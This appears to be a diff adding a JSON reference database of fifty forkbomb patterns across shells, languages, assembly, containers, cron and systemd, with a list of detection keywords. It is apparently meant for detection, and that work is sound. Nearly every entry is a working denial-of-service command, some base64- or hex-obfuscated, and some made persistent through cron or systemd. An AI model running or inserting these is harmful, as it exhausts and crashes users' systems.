@@ -1,0 +1,601 @@
+{
+  "metadata": {
+    "version": "1.0",
+    "last_updated": "2025-12-17",
+    "description": "Comprehensive database of known forkbomb patterns across different systems and languages",
+    "total_patterns": 50
+  },
+  "forkbombs": [
+    {
+      "id": 1,
+      "system": "Unix/Linux - Bash/sh",
+      "pattern": ":(){ :|:& };:",
+      "description": "Classic bash forkbomb - most common variant",
+      "severity": "critical",
+      "variations": [
+        ":(){ :|: & };:",
+        ":() { :|:& };:",
+        ":(){ :|:&};:",
+        ".() { .|.& } ; ."
+      ]
+    },
+    {
+      "id": 2,
+      "system": "Unix/Linux - Bash/sh",
+      "pattern": "bomb() { bomb | bomb & }; bomb",
+      "description": "Named function forkbomb",
+      "severity": "critical",
+      "variations": [
+        "f(){ f|f& };f",
+        "x(){ x|x& };x",
+        "fork() { fork | fork & }; fork"
+      ]
+    },
+    {
+      "id": 3,
+      "system": "Unix/Linux - Bash",
+      "pattern": "$0 & $0",
+      "description": "Self-executing script forkbomb",
+      "severity": "critical",
+      "variations": [
+        "$0 &$0",
+        "$0&$0",
+        "bash $0 & bash $0"
+      ]
+    },
+    {
+      "id": 4,
+      "system": "Unix/Linux - Bash",
+      "pattern": "while true; do $0 & done",
+      "description": "Infinite loop spawning processes",
+      "severity": "critical",
+      "variations": [
+        "while :; do $0 & done",
+        "while [ 1 ]; do $0 & done",
+        "for((;;)){ $0& }"
+      ]
+    },
+    {
+      "id": 5,
+      "system": "Unix/Linux - Bash",
+      "pattern": "fork() { fork & fork & }; fork",
+      "description": "Double fork variant",
+      "severity": "critical",
+      "variations": [
+        "f(){ f& f& };f",
+        "bomb(){ bomb& bomb& };bomb"
+      ]
+    },
+    {
+      "id": 6,
+      "system": "Windows - Batch",
+      "pattern": "%0|%0",
+      "description": "Classic Windows batch forkbomb",
+      "severity": "critical",
+      "variations": [
+        "%0 | %0",
+        "%0|%0&",
+        "@%0|%0"
+      ]
+    },
+    {
+      "id": 7,
+      "system": "Windows - Batch",
+      "pattern": ":s\nstart \"\" %0\ngoto s",
+      "description": "Windows batch loop forkbomb",
+      "severity": "critical",
+      "variations": [
+        ":loop\nstart %0\ngoto loop",
+        ":a\ncall :a\ngoto a"
+      ]
+    },
+    {
+      "id": 8,
+      "system": "Windows - Batch",
+      "pattern": "start \"\" %0 & %0",
+      "description": "Windows start command forkbomb",
+      "severity": "critical",
+      "variations": [
+        "start %0 & %0",
+        "start \"\" \"%~f0\" & \"%~f0\""
+      ]
+    },
+    {
+      "id": 9,
+      "system": "Windows - PowerShell",
+      "pattern": "while($true){Start-Process powershell}",
+      "description": "PowerShell infinite process spawn",
+      "severity": "critical",
+      "variations": [
+        "while(1){Start-Process powershell}",
+        "for(;;){Start-Process powershell}",
+        "1..1e9|%{Start-Process powershell}"
+      ]
+    },
+    {
+      "id": 10,
+      "system": "Windows - PowerShell",
+      "pattern": "function f{f;f};f",
+      "description": "PowerShell recursive function forkbomb",
+      "severity": "critical",
+      "variations": [
+        "function bomb{bomb;bomb};bomb",
+        "function x{x|x};x"
+      ]
+    },
+    {
+      "id": 11,
+      "system": "Windows - PowerShell",
+      "pattern": "while($true){Start-Job{while($true){}}}",
+      "description": "PowerShell job-based forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(1){Start-Job{1}}",
+        "for(;;){Start-Job{for(;;){}}}"
+      ]
+    },
+    {
+      "id": 12,
+      "system": "Python",
+      "pattern": "import os\nwhile True: os.fork()",
+      "description": "Python os.fork() forkbomb",
+      "severity": "critical",
+      "variations": [
+        "import os\nwhile 1: os.fork()",
+        "from os import fork\nwhile True: fork()",
+        "import os;[os.fork() for _ in iter(int,1)]"
+      ]
+    },
+    {
+      "id": 13,
+      "system": "Python",
+      "pattern": "import os;os.fork() and os.fork()",
+      "description": "Python compact forkbomb",
+      "severity": "critical",
+      "variations": [
+        "import os;os.fork();os.fork()",
+        "__import__('os').fork() and __import__('os').fork()"
+      ]
+    },
+    {
+      "id": 14,
+      "system": "Python",
+      "pattern": "import multiprocessing\nwhile True: multiprocessing.Process(target=lambda:1).start()",
+      "description": "Python multiprocessing forkbomb",
+      "severity": "critical",
+      "variations": [
+        "from multiprocessing import Process\nwhile 1: Process(target=lambda:1).start()",
+        "import multiprocessing as m\nwhile True: m.Process().start()"
+      ]
+    },
+    {
+      "id": 15,
+      "system": "Python",
+      "pattern": "import subprocess\nwhile True: subprocess.Popen(['python'])",
+      "description": "Python subprocess spawn forkbomb",
+      "severity": "critical",
+      "variations": [
+        "from subprocess import Popen\nwhile 1: Popen(['python'])",
+        "import subprocess;[subprocess.Popen(['python']) for _ in iter(int,1)]"
+      ]
+    },
+    {
+      "id": 16,
+      "system": "C/C++",
+      "pattern": "#include <unistd.h>\nint main(){while(1)fork();}",
+      "description": "C fork() forkbomb",
+      "severity": "critical",
+      "variations": [
+        "int main(){for(;;)fork();}",
+        "main(){while(1)fork();}",
+        "#include <unistd.h>\nmain(){fork();main();}"
+      ]
+    },
+    {
+      "id": 17,
+      "system": "C/C++",
+      "pattern": "int main(){fork();fork();fork();fork();fork();}",
+      "description": "C exponential fork",
+      "severity": "critical",
+      "variations": [
+        "main(){fork()||fork();}",
+        "main(){fork()&&fork();}"
+      ]
+    },
+    {
+      "id": 18,
+      "system": "C/C++",
+      "pattern": "#include <unistd.h>\nvoid f(){fork();f();} int main(){f();}",
+      "description": "C recursive fork function",
+      "severity": "critical",
+      "variations": [
+        "void bomb(){fork();bomb();} main(){bomb();}",
+        "f(){fork();f();} main(){f();}"
+      ]
+    },
+    {
+      "id": 19,
+      "system": "Java",
+      "pattern": "while(true){Runtime.getRuntime().exec(\"java\")}",
+      "description": "Java Runtime.exec forkbomb",
+      "severity": "critical",
+      "variations": [
+        "for(;;)Runtime.getRuntime().exec(\"java\")",
+        "while(1>0)new ProcessBuilder(\"java\").start()"
+      ]
+    },
+    {
+      "id": 20,
+      "system": "Java",
+      "pattern": "class F{public static void main(String[]a)throws Exception{while(true)new ProcessBuilder(\"java\",\"F\").start();}}",
+      "description": "Java ProcessBuilder forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(true)new ProcessBuilder(\"java\").start()",
+        "for(;;)Runtime.getRuntime().exec(\"java\")"
+      ]
+    },
+    {
+      "id": 21,
+      "system": "Perl",
+      "pattern": "fork while fork",
+      "description": "Perl compact forkbomb",
+      "severity": "critical",
+      "variations": [
+        "fork()while fork()",
+        "fork&&fork while 1",
+        "fork||fork while 1"
+      ]
+    },
+    {
+      "id": 22,
+      "system": "Perl",
+      "pattern": "while(1){fork}",
+      "description": "Perl loop forkbomb",
+      "severity": "critical",
+      "variations": [
+        "for(;;){fork}",
+        "fork for 1..1e9",
+        "map{fork}1..1e9"
+      ]
+    },
+    {
+      "id": 23,
+      "system": "Ruby",
+      "pattern": "loop{fork}",
+      "description": "Ruby loop fork",
+      "severity": "critical",
+      "variations": [
+        "while true;fork;end",
+        "loop{Process.fork}",
+        "1.upto(1/0.0){fork}"
+      ]
+    },
+    {
+      "id": 24,
+      "system": "Ruby",
+      "pattern": "fork{fork{fork{fork{fork}}}}",
+      "description": "Ruby nested fork",
+      "severity": "critical",
+      "variations": [
+        "fork while fork",
+        "Process.fork while Process.fork"
+      ]
+    },
+    {
+      "id": 25,
+      "system": "PHP",
+      "pattern": "<?php while(1){pcntl_fork();} ?>",
+      "description": "PHP pcntl_fork forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(true)pcntl_fork();",
+        "for(;;)pcntl_fork();",
+        "<?php for(;;){pcntl_fork();} ?>"
+      ]
+    },
+    {
+      "id": 26,
+      "system": "PHP",
+      "pattern": "<?php while(1){exec('php '.$_SERVER['SCRIPT_FILENAME']);} ?>",
+      "description": "PHP exec self-spawn",
+      "severity": "critical",
+      "variations": [
+        "while(1)shell_exec('php '.__FILE__);",
+        "for(;;)system('php '.__FILE__);"
+      ]
+    },
+    {
+      "id": 27,
+      "system": "JavaScript/Node.js",
+      "pattern": "require('child_process').fork(__filename)",
+      "description": "Node.js fork forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(1)require('child_process').fork(__filename)",
+        "setInterval(()=>require('child_process').fork(__filename),0)",
+        "for(;;)require('child_process').fork(__filename)"
+      ]
+    },
+    {
+      "id": 28,
+      "system": "JavaScript/Node.js",
+      "pattern": "const {fork}=require('child_process');while(1)fork(__filename)",
+      "description": "Node.js destructured fork",
+      "severity": "critical",
+      "variations": [
+        "const cp=require('child_process');while(1)cp.fork(__filename)",
+        "import{fork}from'child_process';while(1)fork(import.meta.url)"
+      ]
+    },
+    {
+      "id": 29,
+      "system": "JavaScript/Node.js",
+      "pattern": "require('child_process').spawn('node',[__filename])",
+      "description": "Node.js spawn forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(1)require('child_process').spawn('node',[__filename])",
+        "setInterval(()=>require('child_process').spawn('node',[__filename]),0)"
+      ]
+    },
+    {
+      "id": 30,
+      "system": "Go",
+      "pattern": "package main\nimport\"os/exec\"\nfunc main(){for{exec.Command(\"go\",\"run\",\".\").Start()}}",
+      "description": "Go exec.Command forkbomb",
+      "severity": "critical",
+      "variations": [
+        "for{exec.Command(\"go\").Start()}",
+        "func main(){go main();main()}"
+      ]
+    },
+    {
+      "id": 31,
+      "system": "Rust",
+      "pattern": "use std::process::Command;fn main(){loop{Command::new(\"cargo\").spawn().ok();}}",
+      "description": "Rust Command spawn forkbomb",
+      "severity": "critical",
+      "variations": [
+        "loop{Command::new(\"rust\").spawn();}",
+        "fn main(){std::process::Command::new(\"cargo\").spawn();main();}"
+      ]
+    },
+    {
+      "id": 32,
+      "system": "Haskell",
+      "pattern": "import System.Posix.Process\nmain=forkProcess main>>main",
+      "description": "Haskell forkProcess",
+      "severity": "critical",
+      "variations": [
+        "main=forkProcess main>>main",
+        "import System.Posix\nmain=fork>>main"
+      ]
+    },
+    {
+      "id": 33,
+      "system": "Lua",
+      "pattern": "while true do os.execute('lua') end",
+      "description": "Lua os.execute forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while 1 do os.execute('lua') end",
+        "for i=1,math.huge do os.execute('lua') end"
+      ]
+    },
+    {
+      "id": 34,
+      "system": "R",
+      "pattern": "while(TRUE){system('Rscript')}",
+      "description": "R system() forkbomb",
+      "severity": "critical",
+      "variations": [
+        "repeat{system('R')}",
+        "for(i in 1:Inf)system('R')"
+      ]
+    },
+    {
+      "id": 35,
+      "system": "Scala",
+      "pattern": "while(true)Runtime.getRuntime.exec(\"scala\")",
+      "description": "Scala Runtime.exec forkbomb",
+      "severity": "critical",
+      "variations": [
+        "Iterator.continually(Runtime.getRuntime.exec(\"scala\")).foreach(_=>())",
+        "Stream.continually(sys.process.Process(\"scala\").run)"
+      ]
+    },
+    {
+      "id": 36,
+      "system": "Kotlin",
+      "pattern": "while(true)Runtime.getRuntime().exec(\"kotlin\")",
+      "description": "Kotlin Runtime.exec forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while(true)ProcessBuilder(\"kotlin\").start()",
+        "generateSequence{Runtime.getRuntime().exec(\"kotlin\")}.forEach{}"
+      ]
+    },
+    {
+      "id": 37,
+      "system": "Swift",
+      "pattern": "import Foundation\nwhile true{Process().launch()}",
+      "description": "Swift Process launch forkbomb",
+      "severity": "critical",
+      "variations": [
+        "while true{Process.launchedProcess(launchPath:\"/usr/bin/swift\",arguments:[])}",
+        "for _ in 0...{Process().launch()}"
+      ]
+    },
+    {
+      "id": 38,
+      "system": "Objective-C",
+      "pattern": "while(1)[NSTask launchedTaskWithLaunchPath:@\"/bin/sh\" arguments:@[]];",
+      "description": "Objective-C NSTask forkbomb",
+      "severity": "critical",
+      "variations": [
+        "for(;;)[[NSTask alloc]launch];",
+        "while(true)[NSTask launchedTaskWithLaunchPath:@\"/usr/bin/objc\" arguments:nil];"
+      ]
+    },
+    {
+      "id": 39,
+      "system": "Assembly (x86)",
+      "pattern": "mov eax,2\nint 0x80\njmp $-5",
+      "description": "x86 Assembly fork syscall",
+      "severity": "critical",
+      "variations": [
+        "fork: mov eax,2; int 0x80; jmp fork",
+        ".loop: mov eax,2; int 0x80; jmp .loop"
+      ]
+    },
+    {
+      "id": 40,
+      "system": "Assembly (x86-64)",
+      "pattern": "mov rax,57\nsyscall\njmp $-7",
+      "description": "x86-64 Assembly fork syscall",
+      "severity": "critical",
+      "variations": [
+        "fork: mov rax,57; syscall; jmp fork",
+        ".loop: mov rax,57; syscall; jmp .loop"
+      ]
+    },
+    {
+      "id": 41,
+      "system": "Bash - Obfuscated",
+      "pattern": "eval \"$(echo ':(){ :|:& };:' | base64 -d)\"",
+      "description": "Base64 encoded forkbomb",
+      "severity": "critical",
+      "variations": [
+        "$(echo Oigpeyg6fDomIH07Ogo=|base64 -d)",
+        "eval $(printf '\\x3a\\x28\\x29\\x7b\\x20\\x3a\\x7c\\x3a\\x26\\x20\\x7d\\x3b\\x3a')"
+      ]
+    },
+    {
+      "id": 42,
+      "system": "Bash - Hex Encoded",
+      "pattern": "$(echo -e '\\x3a\\x28\\x29\\x7b\\x20\\x3a\\x7c\\x3a\\x26\\x20\\x7d\\x3b\\x3a')",
+      "description": "Hex encoded forkbomb",
+      "severity": "critical",
+      "variations": [
+        "eval $(printf '\\x3a\\x28\\x29\\x7b\\x20\\x3a\\x7c\\x3a\\x26\\x20\\x7d\\x3b\\x3a')",
+        "$(xxd -r -p<<<3a28297b203a7c3a2620 7d3b3a)"
+      ]
+    },
+    {
+      "id": 43,
+      "system": "Makefile",
+      "pattern": "all:\n\t$(MAKE) & $(MAKE)",
+      "description": "Makefile recursive make forkbomb",
+      "severity": "critical",
+      "variations": [
+        "all:\n\tmake & make",
+        ".PHONY: bomb\nbomb:\n\t$(MAKE) bomb & $(MAKE) bomb"
+      ]
+    },
+    {
+      "id": 44,
+      "system": "SQL (PostgreSQL)",
+      "pattern": "CREATE FUNCTION f() RETURNS void AS $$ BEGIN PERFORM f(); END; $$ LANGUAGE plpgsql; SELECT f();",
+      "description": "PostgreSQL recursive function",
+      "severity": "high",
+      "variations": [
+        "WITH RECURSIVE bomb AS (SELECT 1 UNION ALL SELECT 1 FROM bomb) SELECT * FROM bomb;"
+      ]
+    },
+    {
+      "id": 45,
+      "system": "Awk",
+      "pattern": "BEGIN{while(1)system(\"awk\");}",
+      "description": "Awk system() forkbomb",
+      "severity": "critical",
+      "variations": [
+        "BEGIN{for(;;)system(\"awk\");}",
+        "{while(1)system(\"awk\")}"
+      ]
+    },
+    {
+      "id": 46,
+      "system": "Sed",
+      "pattern": "sed -e ':a' -e 'p' -e 'ba'",
+      "description": "Sed infinite print loop (resource exhaustion)",
+      "severity": "high",
+      "variations": [
+        "sed ':a;p;ba'",
+        "sed -e ':loop' -e 'p' -e 'b loop'"
+      ]
+    },
+    {
+      "id": 47,
+      "system": "Docker",
+      "pattern": "docker run -d --rm $(docker ps -q | head -1) & docker run -d --rm $(docker ps -q | head -1)",
+      "description": "Docker container spawn bomb",
+      "severity": "critical",
+      "variations": [
+        "while true; do docker run -d alpine & done",
+        "for i in {1..1000}; do docker run -d busybox & done"
+      ]
+    },
+    {
+      "id": 48,
+      "system": "Kubernetes",
+      "pattern": "kubectl run bomb --image=alpine --restart=Always -- sh -c 'kubectl run bomb --image=alpine'",
+      "description": "Kubernetes pod spawn bomb",
+      "severity": "critical",
+      "variations": [
+        "while true; do kubectl run pod-$RANDOM --image=alpine & done"
+      ]
+    },
+    {
+      "id": 49,
+      "system": "Cron",
+      "pattern": "* * * * * /bin/bash -c ':(){ :|:& };:'",
+      "description": "Cron-based scheduled forkbomb",
+      "severity": "critical",
+      "variations": [
+        "* * * * * $0 & $0",
+        "@reboot :(){ :|:& };:"
+      ]
+    },
+    {
+      "id": 50,
+      "system": "Systemd",
+      "pattern": "[Service]\nType=forking\nExecStart=/bin/bash -c ':(){ :|:& };:'",
+      "description": "Systemd service forkbomb",
+      "severity": "critical",
+      "variations": [
+        "ExecStart=/bin/sh -c 'while true; do $0 & done'",
+        "ExecStart=/usr/bin/fork-bomb"
+      ]
+    }
+  ],
+  "detection_keywords": [
+    "fork()",
+    "fork",
+    "os.fork",
+    "pcntl_fork",
+    "Process.fork",
+    "child_process.fork",
+    "Runtime.getRuntime().exec",
+    "ProcessBuilder",
+    "Start-Process",
+    "exec.Command",
+    "subprocess.Popen",
+    "multiprocessing.Process",
+    "NSTask",
+    "Process().launch",
+    "forkProcess",
+    "syscall",
+    "int 0x80",
+    ":|:&",
+    "%0|%0",
+    "while(1)",
+    "while(true)",
+    "for(;;)",
+    "loop{",
+    "while true",
+    "while :;",
+    "$0 &",
+    "start \"\" %0"
+  ]
+}
